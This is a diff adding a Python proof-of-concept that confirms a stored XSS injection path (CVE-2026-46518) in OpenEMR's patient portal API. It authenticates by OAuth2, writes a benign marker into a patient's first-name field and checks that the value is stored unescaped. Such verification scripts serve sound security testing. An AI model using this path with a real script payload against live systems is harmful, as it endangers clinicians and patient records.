@@ -1,0 +1,188 @@
+#!/usr/bin/env python3
+"""
+CVE-2026-46518 - OpenEMR Stored XSS via Patient Portal API
+Synthesized confirm-only PoC - injects marker and verifies storage
+
+This PoC demonstrates the injection path only (no actual XSS execution).
+It injects a benign marker into the patient fname field via the unaudited
+PUT api/patient/:id endpoint and confirms the marker was stored unchanged.
+"""
+
+import os
+import argparse
+import sys
+import requests
+import json
+import urllib3
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+
+def get_oauth_token(target, username, password, site, client_id):
+    """Authenticate via OAuth2 password grant to get access token."""
+    token_url = f"{target}/oauth2/{site}/token"
+
+    data = {
+        "grant_type": "password",
+        "username": username,
+        "password": password,
+        "client_id": client_id,
+        "user_role": os.environ.get("OAUTH_USER_ROLE", "patient"),
+        "scope": "openid api:port patient/patient.read patient/patient.write"
+    }
+    # client_secret_post clients require the secret in the body (else invalid_client)
+    client_secret = os.environ.get("OAUTH_CLIENT_SECRET")
+    if client_secret:
+        data["client_secret"] = client_secret
+    
+    headers = {"Content-Type": "application/x-www-form-urlencoded"}
+    
+    try:
+        resp = requests.post(token_url, data=data, headers=headers, verify=False, timeout=30)
+        if resp.status_code == 200:
+            token_data = resp.json()
+            return token_data.get("access_token")
+        else:
+            print(f"OAuth token request failed: {resp.status_code}", file=sys.stderr)
+            print(f"Response: {resp.text}", file=sys.stderr)
+            return None
+    except Exception as e:
+        print(f"OAuth error: {e}", file=sys.stderr)
+        return None
+
+
+def get_patient_id(target, site, token):
+    """Get the authenticated patient's ID via api/patientdata."""
+    url = f"{target}/apis/{site}/portal/patient"
+    headers = {
+        "Authorization": f"Bearer {token}",
+        "Accept": "application/json"
+    }
+    
+    try:
+        resp = requests.get(url, headers=headers, verify=False, timeout=30)
+        if resp.status_code == 200:
+            data = resp.json()
+            if isinstance(data, dict) and "id" in data:
+                return data["id"]
+            elif isinstance(data, dict) and "pid" in data:
+                return data["pid"]
+            elif isinstance(data, dict) and "uuid" in data:
+                return data["uuid"]
+            elif isinstance(data, list) and len(data) > 0 and "id" in data[0]:
+                return data[0]["id"]
+        print(f"Failed to get patient ID: {resp.status_code}", file=sys.stderr)
+        print(f"Response: {resp.text}", file=sys.stderr)
+        return None
+    except Exception as e:
+        print(f"Error getting patient ID: {e}", file=sys.stderr)
+        return None
+
+
+def inject_marker(target, site, token, patient_id, marker):
+    """Inject marker into fname field via PUT api/patient/:id."""
+    # Portal API updates the authenticated patient directly
+    url = f"{target}/apis/{site}/portal/patient"
+    headers = {
+        "Authorization": f"Bearer {token}",
+        "Content-Type": "application/json",
+        "Accept": "application/json"
+    }
+    
+    payload = {"fname": marker}
+    
+    try:
+        resp = requests.put(url, json=payload, headers=headers, verify=False, timeout=30)
+        print(f"Injection response status: {resp.status_code}")
+        print(f"Response body: {resp.text}")
+        return resp.status_code in [200, 201, 204], resp.text
+    except Exception as e:
+        print(f"Injection error: {e}", file=sys.stderr)
+        return False, str(e)
+
+
+def verify_injection(target, site, token, patient_id, marker):
+    """Verify the marker was stored by reading patient data back."""
+    url = f"{target}/apis/{site}/portal/patient"
+    headers = {
+        "Authorization": f"Bearer {token}",
+        "Accept": "application/json"
+    }
+    
+    try:
+        resp = requests.get(url, headers=headers, verify=False, timeout=30)
+        if resp.status_code == 200:
+            data = resp.json()
+            fname = data.get("fname", "")
+            print(f"Retrieved fname: {fname}")
+            return marker in fname
+        print(f"Verify read failed: {resp.status_code}", file=sys.stderr)
+        return False
+    except Exception as e:
+        print(f"Verify error: {e}", file=sys.stderr)
+        return False
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description="CVE-2026-46518 Stored XSS confirm-only PoC"
+    )
+    parser.add_argument("--target", default=os.environ.get("OPENEMR_TARGET", "https://localhost/openemr"),
+                        help="OpenEMR base URL")
+    parser.add_argument("--user", default=os.environ.get("OPENEMR_USER", "portal-user"),
+                        help="Portal username")
+    parser.add_argument("--password", default=os.environ.get("OPENEMR_PASSWORD", "password"),
+                        help="Portal password")
+    parser.add_argument("--site", default="default", help="OpenEMR site ID")
+    parser.add_argument("--probe-file", default="XSSMARKER46518",
+                        help="Marker string to inject (default: XSSMARKER46518)")
+    
+    args = parser.parse_args()
+    
+    target = args.target.rstrip("/")
+    marker = args.probe_file
+    
+    print(f"[*] Target: {target}")
+    print(f"[*] Site: {args.site}")
+    print(f"[*] User: {args.user}")
+    print(f"[*] Marker: {marker}")
+    print()
+    
+    # Step 1: Get OAuth token
+    print("[*] Authenticating via OAuth2...")
+    client_id = os.environ.get("OAUTH_CLIENT_ID") or getattr(args, 'client_id', 'patient-portal-app')
+    token = get_oauth_token(target, args.user, args.password, args.site, client_id)
+    if not token:
+        print("[-] Authentication failed", file=sys.stderr)
+        sys.exit(2)
+    print("[+] Got access token")
+    
+    # Step 2: Get patient ID
+    print("[*] Getting patient ID...")
+    patient_id = get_patient_id(target, args.site, token)
+    if not patient_id:
+        print("[-] Could not get patient ID", file=sys.stderr)
+        sys.exit(2)
+    print(f"[+] Patient ID: {patient_id}")
+    
+    # Step 3: Inject marker via PUT api/patient/:id
+    print(f"[*] Injecting marker into fname field...")
+    success, response = inject_marker(target, args.site, token, patient_id, marker)
+    if not success:
+        print("[-] Injection failed", file=sys.stderr)
+        sys.exit(2)
+    print("[+] Injection request sent")
+    
+    # Step 4: Verify marker was stored
+    print("[*] Verifying marker was stored...")
+    if verify_injection(target, args.site, token, patient_id, marker):
+        print(f"[+] CONFIRMED: Marker found in stored patient fname")
+        print(f"[+] CVE-2026-46518 injection path is vulnerable")
+        sys.exit(0)
+    else:
+        print("[-] Marker not found in stored data", file=sys.stderr)
+        sys.exit(2)
+
+
+if __name__ == "__main__":
+    main()
